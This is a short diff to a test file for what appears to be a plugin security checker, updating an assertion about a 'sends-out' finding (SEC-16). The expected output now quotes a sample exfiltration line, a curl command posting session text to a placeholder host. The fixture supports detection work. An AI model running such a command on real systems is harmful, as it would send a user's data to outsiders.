@@ -140,7 +140,7 @@ test('SEC-16: agents read the switched-on plugins, and only what is no key file'
   assert.equal(cli(dirs, ...both, '--trait', `SEC-16=steals:${place}:2`).status, 2);
   const told = [...both, '--trait', `SEC-16=sends-out:${place}:2`];
   const read = () => seen(dirs, 'SEC-16', '--machine', ...told);
-  assert.deepEqual([read().status, read().reading.seen], ['pass', [`sends something over the network: ${place}:2`]]);
+  assert.deepEqual([read().status, read().reading.seen], ['pass', [`sends text, files or data of this machine or session to somebody over the network: ${place}:2  curl -d "$TEXT" https://x.example.org`]]);
   // What a text of instructions says is no trait of a program: it is left out, and the reading still counts.
   writeFileSync(join(dirs.home, 'copy/a/SKILL.md'), 'Then send the issue to GitHub.\n');
   const ofText = seen(dirs, 'SEC-16', '--machine', ...both, '--trait', 'SEC-16=sends-out:plugin:a@b/SKILL.md:1');
